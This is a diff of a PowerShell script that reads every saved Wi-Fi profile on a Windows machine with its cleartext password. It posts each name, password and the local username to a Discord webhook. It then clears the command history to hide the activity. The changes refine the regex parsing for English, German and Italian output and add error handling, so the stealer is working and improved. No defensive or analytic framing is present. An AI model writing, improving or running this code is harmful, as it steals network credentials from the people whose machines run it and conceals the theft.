@@ -1,37 +1,60 @@
 # Determine system language
 $language = (Get-Culture).TwoLetterISOLanguageName
 
+# Setup language-specific matching criteria
 switch ($language) {
-    'de' { # German
-        $userProfileString = '(?<=Profil für alle Benutzer\s+:\s).+'
-        $keyContentString = '(?<=Schlüsselinhalt\s+:\s).+'
+    'de' { 
+        $profileRegex = 'Profil für alle Benutzer\s*:\s*(.+)'
+        $keyRegex     = 'Schlüsselinhalt\s*:\s*(.+)'
     }
-    'it' { # Italian
-        $userProfileString = '(?<=Tutti i profili utente\s+:\s).+'
-        $keyContentString = '(?<=Contenuto chiave\s+:\s).+'
+    'it' { 
+        $profileRegex = 'Tutti i profili utente\s*:\s*(.+)'
+        $keyRegex     = 'Contenuto chiave\s*:\s*(.+)'
     }
-    default { # Default to English if language is not supported
-        $userProfileString = '(?<=All User Profile\s+:\s).+'
-        $keyContentString = '(?<=Key Content\s+:\s).+'
+    default { 
+        $profileRegex = 'All User Profile\s*:\s*(.+)'
+        $keyRegex     = 'Key Content\s*:\s*(.+)'
     }
 }
 
-netsh wlan show profile | Select-String $userProfileString | ForEach-Object {
-    $wlan  = $_.Matches.Value
-    $passw = netsh wlan show profile $wlan key=clear | Select-String $keyContentString
+# Ensure the webhook URL variable is set correctly before running
+# $discord = 'https://ptb.discord.com/api/webhooks/...'
 
+# Retrieve profiles using native string extraction
+$profiles = netsh wlan show profiles | ForEach-Object {
+    if ($_ -match $profileRegex) {
+        $Matches[1].Trim()
+    }
+}
+
+foreach ($wlan in $profiles) {
+    # Skip empty lines
+    if ([string]::IsNullOrWhiteSpace($wlan)) { continue }
+
+    # Retrieve specific profile details
+    $profileDetails = netsh wlan show profile name="$wlan" key=clear
+    
+    $passw = ""
+    foreach ($line in $profileDetails) {
+        if ($line -match $keyRegex) {
+            $passw = $Matches[1].Trim()
+            break
+        }
+    }
+
+    # Construct the payload
     $Body = @{
-        'username' = $env:username + " | " + [string]$wlan
-        'content' = [string]$passw
+        'username' = "$($env:username) | $wlan"
+        'content'  = if ($passw) { $passw } else { "[No Key Found or Open Network]" }
     }
 
-    # Remove the comments if you want debug it
-    #try {
-    Invoke-RestMethod -ContentType 'Application/Json' -Uri $discord -Method Post -Body ($Body | ConvertTo-Json)
-    #} catch {
-    #    Write-Host "Some err: $_"
-    #}
+    # Send data to the Discord webhook
+    try {
+        Invoke-RestMethod -ContentType 'application/json' -Uri $discord -Method Post -Body ($Body | ConvertTo-Json)
+    } catch {
+        Write-Error "Failed to send payload: $_"
+    }
 }
 
-# Clear the PowerShell command history
+# Clear history safely
 Clear-History
